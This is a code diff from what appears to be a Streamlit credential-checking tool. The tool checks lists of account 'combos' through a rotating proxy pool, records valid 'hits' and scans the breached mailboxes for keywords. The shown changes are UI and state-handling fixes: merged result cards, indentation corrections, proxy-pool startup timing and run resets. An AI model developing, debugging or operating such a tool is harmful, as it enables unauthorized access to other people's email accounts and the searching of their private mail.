+            # KW-EMPTY-3: the merged card. kw_cleared_n already counts the empty
+            # mailboxes, so this is one figure and not a sum of two. The label is
+            # long on purpose and wraps inside its own column.
             "<div style='flex:1;min-width:104px;background:rgba(148,163,184,.10);"
             "border:1px solid rgba(148,163,184,.35);border-radius:12px;padding:12px 14px'>"
             "<div style='font-size:26px;font-weight:800;line-height:1'>"
-            + str(max(0, _clear_n - empty_n)) + "</div>"
-            "<div style='font-size:12px;opacity:.75;margin-top:4px'>Scanned clean</div>"
-            "</div>"
-            "<div style='flex:1;min-width:104px;background:rgba(56,189,248,.10);"
-            "border:1px solid rgba(56,189,248,.35);border-radius:12px;padding:12px 14px'>"
-            "<div style='font-size:26px;font-weight:800;line-height:1'>"
-            + str(empty_n) + "</div>"
-            "<div style='font-size:12px;opacity:.75;margin-top:4px'>Scanned, empty mailbox</div>"
+            + str(_clear_n) + "</div>"
+            "<div style='font-size:12px;opacity:.75;margin-top:4px;line-height:1.25'>"
+            "Account scanned no hit found in the mailbox</div>"
             "</div></div>"
         )
         # v13.86 FIX KW-EMPTY-2: NO ROWS IS NOT "NOTHING HAPPENED". This used to
@@ -26017,6 +26274,7 @@ def render_kw_panel():
         trace_target.markdown(_kw_trace_html(trace), unsafe_allow_html=True)
     else:
         trace_target.caption("No scan trace yet.")
+
 
 # v13.86 FIX KW-SCAN-TAIL-1: COLLECT WHAT THE RUN COULD NOT WAIT FOR. The scan
 # pool is a handful of workers against scans that take 13-30s, so a run of any
@@ -26083,6 +26341,7 @@ if not STATE.get("run_active"):
         except Exception:
             pass
 
+
 class _NullUI:
     def progress(self, *a, **k):
         return self
@@ -26105,8 +26364,10 @@ class _NullUI:
     def metric(self, *a, **k):
         return self
 
+
 progress_bar = _NullUI()
 status_text = _NullUI()
+
 
 def _bucket_combo_html(line, col):
     """One bucket line -> the combo in bold, wrapping. Verdict tail dropped."""
@@ -26116,6 +26377,7 @@ def _bucket_combo_html(line, col):
             "font-weight:700;color:%s;white-space:pre-wrap;word-break:break-all;"
             "overflow-wrap:anywhere;max-width:100%%'>%s</div>"
             % (col, html.escape(combo)))
+
 
 _autostart = str_lit.session_state.pop("_batch_autostart", None)
 if _autostart:
@@ -26135,7 +26397,7 @@ if stop_engine_btn:
         _stop_rec = {}
     if _stop_rec.get("state") == "running":
         runstate.note("Stopped by user (Stop button)")
-    str_lit.rerun()
+        str_lit.rerun()
 
 # v13.86 FIX KW-13: A RELOAD REBUILDS THE TABS. A refresh never sets
 # start_engine_btn, and block 106 is the body of the try INSIDE the branch below,
@@ -26224,13 +26486,13 @@ if not start_engine_btn and (str_lit.session_state.get("kw_hits_results")
         _kw_panel["head"] = str_lit.empty()
         _kw_panel["trace"] = str_lit.empty()
         _kw_panel["rescan"] = str_lit.empty()
-    try:
-        _kw_live.empty()
-        _kw_live_rescan.empty()
-        _kw_trace_slot.empty()
-    except Exception:
-        pass
-    render_kw_panel()
+        try:
+            _kw_live.empty()
+            _kw_live_rescan.empty()
+            _kw_trace_slot.empty()
+        except Exception:
+            pass
+        render_kw_panel()
 
 if start_engine_btn:
     if _AI is not None:
@@ -26252,7 +26514,9 @@ if start_engine_btn:
     # run shows "still scanning" again while its own queue is live.
     # v13.86 FIX KW-PROVEN-1: and the proven endpoints go too - they describe THIS
     # run's verdicts, and a stale host from the last run would be tried first on
-    # every account of this one.
+    # every account of this one. The DOMAIN cache is NOT reset (KW-OPEN-4): it is
+    # this user's own memory of endpoints that genuinely answered, and throwing it
+    # away at the start of every run would put the ladder back on every account.
     # v13.86 FIX KW-FILTER-5: THE TWO FILTER KEYS ARE NOT ASSIGNED HERE ANY MORE.
     # They are widget-bound, the module-level first paint has already built those
     # widgets, and Streamlit 1.66 raises StreamlitWidgetAlreadyInstantiatedError
@@ -26276,11 +26540,11 @@ if start_engine_btn:
     str_lit.session_state["_kw_export_ts"] = 0.0
     str_lit.session_state["_kw_arm_hits"] = 0.0
     str_lit.session_state["_kw_arm_trace"] = 0.0
-# @@SUB 106.1 KW_RUN_RESET_LEFT
+    # @@SUB 106.1 KW_RUN_RESET_LEFT
     str_lit.session_state["kw_scan_settled"] = False
     str_lit.session_state["kw_scan_left"] = 0
     str_lit.session_state["kw_proven"] = {}
-# @@ENDSUB 106.1
+    # @@ENDSUB 106.1
     try:
         str_lit.session_state.pop("_kw_rescan_until", None)
     except Exception:
@@ -26296,7 +26560,6 @@ if start_engine_btn:
     status_text = str_lit.empty()
     status_text.info("⏳ Opening the engine - resolving hosts, pre-testing the proxy pool, "
                      "geo-tagging nodes.")
-
     log_startup(f"Live checking engine execution triggered in [{CFG['MODE_NAME']}] mode "
                 f"on category: [{engine_action_mode}].")
     log_startup(
@@ -26317,11 +26580,9 @@ if start_engine_btn:
         f"direct_first={CFG.get('DIRECT_FIRST')} mail_spot={CFG.get('MAIL_SPOT_CHECK')} "
         f"batch={_batch_size if _batch_on else 'off'}"
     )
-
     resume_lines = []
     if engine_action_mode == "Resume Unfinished":
         resume_lines = runstate.remaining()
-
     _label_to_key = dict(RESULT_ACTION_MODES)
 
     def _raw_of(line):
@@ -26347,14 +26608,11 @@ if start_engine_btn:
     _cs_run_lbl = _cs_label()
     if _cs_run_lbl:
         category_queue_map[_cs_run_lbl] = _cs_selection_combos()
-
     accounts_to_check = category_queue_map.get(engine_action_mode, [])
-
     if _autostart:
         accounts_to_check = [str(x) for x in _autostart if str(x).strip()]
         log_startup(f"BATCH CONTINUE -> {len(accounts_to_check)} account(s) carried over.")
     str_lit.session_state.pop("_batch_hit", None)
-
     if not accounts_to_check:
         str_lit.warning(f"⚠ No accounts found in the selected category: "
                         f"'{engine_action_mode}'.")
@@ -26368,7 +26626,6 @@ if start_engine_btn:
     else:
         active_proxy_pool = get_filtered_active_proxies()
         filtered_pool[:] = active_proxy_pool
-
         try:
             _prev_tg = list(_user_state().get("probe_targets_override") or [])
         except Exception:
@@ -26377,10 +26634,8 @@ if start_engine_btn:
             accounts_to_check,
             cap=max(1, int(CFG.get("PROBE_MAX_TARGETS", PROBE_MAX_TARGETS_DEFAULT))))
         _targets_changed = bool(_tg) and list(_tg) != _prev_tg
-
         with alive_pool_lock:
             _pool_warm = bool(alive_pool)
-
         # v13.86 FIX KW-START-1: 20s + a 45s synchronous probe was up to 65s of
         # dead time before the first account was dispatched. 5s + 20s now, and the
         # run starts on whatever the pool holds either way - an account that finds
@@ -26405,7 +26660,6 @@ if start_engine_btn:
                 daemon=True, name="start-refresh").start()
             log_probe_event("start: pool warm, target changed -> background refresh, "
                             "run starts immediately")
-
         _armed_plan = 0
         if alive_pool:
             active_proxy_pool = list(alive_pool)
@@ -26436,7 +26690,6 @@ if start_engine_btn:
             active_proxy_pool = list(filtered_pool)
             log_startup(f"ARMED POOL -> empty pool with STRICT OFF, so the {len(active_proxy_pool)} "
                         f"filtered line(s) are armed UNVALIDATED.")
-
         log_startup(
             f"PROXY HEALTH BANNER -> loaded={len(all_proxies)} filtered={len(filtered_pool)} "
             f"alive={len(alive_pool)} quarantined={quarantine_size()}"
@@ -26470,7 +26723,6 @@ if start_engine_btn:
                 "DIRECT. Press 📥 Fetch & Test All Proxies, then try again - that is a pool "
                 "problem, not a mailbox problem."
             )
-
         with session_state_lock:
             str_lit.session_state.valid_results = load_persistent_valid_results()
             str_lit.session_state.run_valid_count = 0
@@ -26493,13 +26745,11 @@ if start_engine_btn:
             str_lit.session_state.last_checked_index = 0
             str_lit.session_state.engine_has_run = True
             str_lit.session_state.run_completion_status = "Unfinished"
-
-            start_dt = datetime.now()
-            _run_stamp = start_dt.strftime("%Y%m%d_%H%M%S")
-            str_lit.session_state.start_timestamp = start_dt.strftime("%Y-%m-%d %H:%M:%S")
-            str_lit.session_state.end_timestamp = None
-            str_lit.session_state.total_duration = None
-
+        start_dt = datetime.now()
+        _run_stamp = start_dt.strftime("%Y%m%d_%H%M%S")
+        str_lit.session_state.start_timestamp = start_dt.strftime("%Y-%m-%d %H:%M:%S")
+        str_lit.session_state.end_timestamp = None
+        str_lit.session_state.total_duration = None
         exec_tab1, exec_tab2, exec_tab3 = str_lit.tabs(
             ["⚡ Live Execution Stream", "📊 Live Report Log & Analytics",
              "🔎 Live Keywords Hit"])
@@ -26549,23 +26799,22 @@ if start_engine_btn:
             _kw_panel["head"] = str_lit.empty()
             _kw_panel["trace"] = str_lit.empty()
             _kw_panel["rescan"] = str_lit.empty()
-        # v13.86 FIX KW-PANEL-9: the copy under the controls is blanked now the tab
-        # exists - the module-level first paint already drew the whole panel there,
-        # so without this the panel would sit on the page twice during a run.
-        # KW-SLOT-1: _kw_trace_slot goes with it, or the log appears under the
-        # controls AND in the tab and the under-controls copy is the frozen one.
-        # KW-FILTER-3: the filter slot stays - the selectors are used from the
-        # controls, not from the tab.
-        try:
-            _kw_live.empty()
-            _kw_live_rescan.empty()
-            _kw_trace_slot.empty()
-        except Exception:
-            pass
-        # First paint inside the tab, so it is populated before the first account
-        # is dispatched rather than after it.
-        render_kw_panel()
-
+            # v13.86 FIX KW-PANEL-9: the copy under the controls is blanked now the tab
+            # exists - the module-level first paint already drew the whole panel there,
+            # so without this the panel would sit on the page twice during a run.
+            # KW-SLOT-1: _kw_trace_slot goes with it, or the log appears under the
+            # controls AND in the tab and the under-controls copy is the frozen one.
+            # KW-FILTER-3: the filter slot stays - the selectors are used from the
+            # controls, not from the tab.
+            try:
+                _kw_live.empty()
+                _kw_live_rescan.empty()
+                _kw_trace_slot.empty()
+            except Exception:
+                pass
+            # First paint inside the tab, so it is populated before the first account
+            # is dispatched rather than after it.
+            render_kw_panel()
         _full_queue = (accounts_to_check[:CFG["MAX_ACCOUNTS"]]
                        if CFG["MAX_ACCOUNTS"] > 0 else list(accounts_to_check))
         if _batch_on and _batch_size > 0 and len(_full_queue) > _batch_size:
@@ -26655,6 +26904,7 @@ if start_engine_btn:
                     except Exception:
                         pass
                 clear_task_cfg()
+
 # @@END 105 RUN_TRIGGER_UI
 
 # @@BLOCK 106 RUN_LOOP deps=009,014,083,105
